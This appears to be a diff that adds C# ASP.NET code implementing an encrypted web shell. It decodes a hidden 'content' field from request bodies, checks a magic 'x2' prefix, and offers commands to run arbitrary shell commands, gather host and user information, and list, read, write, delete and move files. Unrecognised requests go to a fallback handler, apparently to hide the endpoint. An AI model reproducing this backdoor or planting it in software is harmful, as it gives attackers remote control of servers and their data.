@@ -1,0 +1,143 @@
+System.Web.HttpContext xtCtx = System.Web.HttpContext.Current;
+string xtBody = "";
+using (System.IO.StreamReader xtSr = new System.IO.StreamReader(xtCtx.Request.InputStream, System.Text.Encoding.UTF8)) {
+    xtBody = xtSr.ReadToEnd();
+}
+int xtPos = xtBody.LastIndexOf("\"content\":\"", System.StringComparison.Ordinal);
+if (xtPos < 0) {
+    xtFallback(xtCtx);
+    return;
+}
+int xtStart = xtPos + 11;
+int xtEnd = xtBody.IndexOf('"', xtStart);
+if (xtEnd < 0) {
+    xtFallback(xtCtx);
+    return;
+}
+byte[] xtRaw2 = xtB64d(xtCrypt(xtBody.Substring(xtStart, xtEnd - xtStart)));
+if (xtRaw2 == null) {
+    xtFallback(xtCtx);
+    return;
+}
+string xtPlain = System.Text.Encoding.UTF8.GetString(xtRaw2);
+string[] xtParts = xtPlain.Split(new char[] { '|' });
+if (xtParts.Length < 2 || xtParts[0] != "x2") {
+    xtFallback(xtCtx);
+    return;
+}
+string xtOp = xtParts[1];
+string[] xtArgs = new string[xtParts.Length];
+for (int xtI = 2; xtI < xtParts.Length; xtI++) {
+    xtArgs[xtI - 1] = xtParts[xtI];
+}
+string xtCwd = System.IO.Directory.GetCurrentDirectory();
+try {
+    if (xtOp == "ping") {
+        xtReply(xtCtx, true, new byte[0]);
+    } else if (xtOp == "info") {
+        System.Text.StringBuilder o = new System.Text.StringBuilder();
+        o.Append("OsInfo=").Append(System.Environment.OSVersion.ToString()).Append("\n");
+        o.Append("CurrentDir=").Append(xtCwd).Append("\n");
+        string root = xtCtx.Server.MapPath("/");
+        if (root == null || root.Length == 0) { root = xtCwd; }
+        o.Append("FileRoot=").Append(root).Append("\n");
+        o.Append("ProcessArch=").Append(System.IntPtr.Size == 8 ? "x64" : "x86").Append("\n");
+        o.Append("Hostname=").Append(System.Environment.MachineName).Append("\n");
+        o.Append("CurrentUser=").Append(System.Environment.UserName).Append("\n");
+        string lip = xtCtx.Request.ServerVariables["LOCAL_ADDR"];
+        if (lip != null && lip.Length > 0) { o.Append("LocalIp=").Append(lip).Append("\n"); }
+        xtReply(xtCtx, true, System.Text.Encoding.UTF8.GetBytes(o.ToString()));
+    } else if (xtOp == "exec") {
+        string cmd = xtParts.Length > 2 ? System.Text.Encoding.UTF8.GetString(xtB64d(xtParts[2])) : "";
+        xtReply(xtCtx, true, xtRun(cmd, xtCwd));
+    } else if (xtOp == "ls") {
+        string path = xtParts.Length > 2 ? System.Text.Encoding.UTF8.GetString(xtB64d(xtParts[2])) : "";
+        if (path.Length == 0) { path = xtCwd; }
+        if (!System.IO.Directory.Exists(path)) {
+            xtReply(xtCtx, false, System.Text.Encoding.UTF8.GetBytes("cannot open dir: " + path));
+        } else {
+            System.Text.StringBuilder o = new System.Text.StringBuilder();
+            string[] dirs = System.IO.Directory.GetDirectories(path);
+            for (int i = 0; i < dirs.Length; i++) {
+                System.IO.DirectoryInfo di = new System.IO.DirectoryInfo(dirs[i]);
+                o.Append('d').Append('\t').Append(xtPerm(true)).Append('\t').Append(0).Append('\t')
+                    .Append(xtFmt((long)(di.LastWriteTime.ToUniversalTime() - new System.DateTime(1970, 1, 1)).TotalMilliseconds))
+                    .Append('\t').Append(di.Name).Append('\n');
+            }
+            string[] files = System.IO.Directory.GetFiles(path);
+            for (int i = 0; i < files.Length; i++) {
+                System.IO.FileInfo fi = new System.IO.FileInfo(files[i]);
+                o.Append('f').Append('\t').Append(xtPerm(false)).Append('\t').Append(fi.Length).Append('\t')
+                    .Append(xtFmt((long)(fi.LastWriteTime.ToUniversalTime() - new System.DateTime(1970, 1, 1)).TotalMilliseconds))
+                    .Append('\t').Append(fi.Name).Append('\n');
+            }
+            xtReply(xtCtx, true, System.Text.Encoding.UTF8.GetBytes(o.ToString()));
+        }
+    } else if (xtOp == "read") {
+        string path = xtParts.Length > 2 ? System.Text.Encoding.UTF8.GetString(xtB64d(xtParts[2])) : "";
+        long off = xtParts.Length > 3 ? System.Int64.Parse(System.Text.Encoding.UTF8.GetString(xtB64d(xtParts[3])).Trim()) : 0L;
+        int n = xtParts.Length > 4 ? System.Int32.Parse(System.Text.Encoding.UTF8.GetString(xtB64d(xtParts[4])).Trim()) : 0;
+        using (System.IO.FileStream fs = new System.IO.FileStream(path, System.IO.FileMode.Open, System.IO.FileAccess.Read)) {
+            fs.Seek(off, System.IO.SeekOrigin.Begin);
+            byte[] buf = new byte[n > 0 ? n : 0];
+            int r = n > 0 ? fs.Read(buf, 0, n) : 0;
+            byte[] got = new byte[r];
+            System.Array.Copy(buf, 0, got, 0, r);
+            xtReply(xtCtx, true, got);
+        }
+    } else if (xtOp == "write") {
+        string path = xtParts.Length > 2 ? System.Text.Encoding.UTF8.GetString(xtB64d(xtParts[2])) : "";
+        long off = xtParts.Length > 3 ? System.Int64.Parse(System.Text.Encoding.UTF8.GetString(xtB64d(xtParts[3])).Trim()) : 0L;
+        byte[] data = xtParts.Length > 4 ? xtB64d(xtParts[4]) : new byte[0];
+        if (data == null) { data = new byte[0]; }
+        if (off == 0L) {
+            using (System.IO.FileStream fs = new System.IO.FileStream(path, System.IO.FileMode.Create)) {
+                fs.Write(data, 0, data.Length);
+            }
+        } else {
+            using (System.IO.FileStream fs = new System.IO.FileStream(path, System.IO.FileMode.OpenOrCreate)) {
+                fs.Seek(off, System.IO.SeekOrigin.Begin);
+                fs.Write(data, 0, data.Length);
+            }
+        }
+        xtReply(xtCtx, true, new byte[0]);
+    } else if (xtOp == "size") {
+        string path = xtParts.Length > 2 ? System.Text.Encoding.UTF8.GetString(xtB64d(xtParts[2])) : "";
+        if (!System.IO.File.Exists(path)) {
+            xtReply(xtCtx, false, System.Text.Encoding.UTF8.GetBytes("file not found: " + path));
+        } else {
+            xtReply(xtCtx, true, System.Text.Encoding.UTF8.GetBytes(new System.IO.FileInfo(path).Length.ToString()));
+        }
+    } else if (xtOp == "del") {
+        string path = xtParts.Length > 2 ? System.Text.Encoding.UTF8.GetString(xtB64d(xtParts[2])) : "";
+        if (System.IO.File.Exists(path)) {
+            System.IO.File.Delete(path);
+        } else if (System.IO.Directory.Exists(path)) {
+            System.IO.Directory.Delete(path, false);
+        } else {
+            xtReply(xtCtx, false, System.Text.Encoding.UTF8.GetBytes("delete failed: " + path));
+            return;
+        }
+        xtReply(xtCtx, true, new byte[0]);
+    } else if (xtOp == "mkdir") {
+        string path = xtParts.Length > 2 ? System.Text.Encoding.UTF8.GetString(xtB64d(xtParts[2])) : "";
+        System.IO.Directory.CreateDirectory(path);
+        xtReply(xtCtx, true, new byte[0]);
+    } else if (xtOp == "mv") {
+        string from = xtParts.Length > 2 ? System.Text.Encoding.UTF8.GetString(xtB64d(xtParts[2])) : "";
+        string to = xtParts.Length > 3 ? System.Text.Encoding.UTF8.GetString(xtB64d(xtParts[3])) : "";
+        if (System.IO.File.Exists(from)) {
+            System.IO.File.Move(from, to);
+        } else if (System.IO.Directory.Exists(from)) {
+            System.IO.Directory.Move(from, to);
+        } else {
+            xtReply(xtCtx, false, System.Text.Encoding.UTF8.GetBytes("rename failed: " + from));
+            return;
+        }
+        xtReply(xtCtx, true, new byte[0]);
+    } else {
+        xtFallback(xtCtx);
+    }
+} catch (System.Exception e) {
+    xtReply(xtCtx, false, System.Text.Encoding.UTF8.GetBytes("ERR: " + e.Message));
+}
